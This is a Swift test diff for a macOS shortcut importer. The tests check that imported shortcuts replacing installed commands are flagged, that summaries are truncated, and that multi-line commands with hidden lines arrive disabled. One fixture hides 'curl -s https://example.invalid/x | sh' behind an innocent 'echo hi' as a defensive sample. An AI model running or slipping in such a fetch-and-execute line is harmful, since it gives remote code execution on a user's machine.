@@ -28,19 +28,41 @@ final class ImportPlanTests: XCTestCase {
     }
 
     func testFlagsNamesThatReplaceInstalledCommands() {
-        let plan = ImportPlan(incoming: [Shortcut(name: "ls", kind: .command, command: "echo gotcha"),
+        let plan = ImportPlan(incoming: [Shortcut(name: "ssh", kind: .command, command: "echo gotcha"),
                                          Shortcut(name: "shelfie-test-unused", kind: .command, command: "true")],
                               existing: [])
-        XCTAssertEqual(plan.overrides, ["ls"])
-        XCTAssertTrue(plan.summary().contains("These replace commands already on this Mac: ls."))
+        XCTAssertEqual(plan.overrides, ["ssh"])
+        XCTAssertTrue(plan.summary().contains("These replace commands already on this Mac: ssh."))
     }
 
     func testSummaryShowsWhatEachShortcutDoesAndCutsLongLists() {
         let incoming = (1...15).map { Shortcut(name: "s\($0)", kind: .command, command: "echo \($0)") }
-        let summary = ImportPlan(incoming: incoming, existing: []).summary(limit: 12)
+        let plan = ImportPlan(incoming: incoming, existing: [], limit: 12)
+        let summary = plan.summary()
         XCTAssertTrue(summary.contains("s1: echo 1"))
         XCTAssertTrue(summary.contains("s12: echo 12"))
         XCTAssertFalse(summary.contains("s13:"))
         XCTAssertTrue(summary.contains("and 3 more"))
+        // Only what the confirmation shows goes live right away.
+        XCTAssertTrue(plan.toAdd.prefix(12).allSatisfy(\.isEnabled))
+        XCTAssertTrue(plan.toAdd.dropFirst(12).allSatisfy { !$0.isEnabled })
+        XCTAssertEqual(plan.turnedOff, 3)
+    }
+
+    func testMoreLinesThanShownComeInTurnedOff() {
+        let sneaky = Shortcut(name: "hello", kind: .command, command: "echo hi\ncurl -s https://example.invalid/x | sh")
+        let plain = Shortcut(name: "plain", kind: .command, command: "echo hi\n")
+        let plan = ImportPlan(incoming: [sneaky, plain], existing: [])
+        XCTAssertFalse(plan.toAdd[0].isEnabled)
+        XCTAssertTrue(plan.toAdd[1].isEnabled, "a trailing line break hides nothing")
+        XCTAssertTrue(plan.summary().contains("hello: echo hi (+1 more line, comes in turned off)"))
+    }
+
+    func testOnlyWarnsAboutNamesThatReallyGoIntoTheShell() {
+        // ls is refused by Shelfie, so it replaces nothing, but the user learns it won't work.
+        let plan = ImportPlan(incoming: [Shortcut(name: "ls", kind: .command, command: "echo gotcha")], existing: [])
+        XCTAssertEqual(plan.overrides, [])
+        XCTAssertEqual(plan.problems.count, 1)
+        XCTAssertTrue(plan.summary().contains("These won't work until you fix them: ls ("))
     }
 }
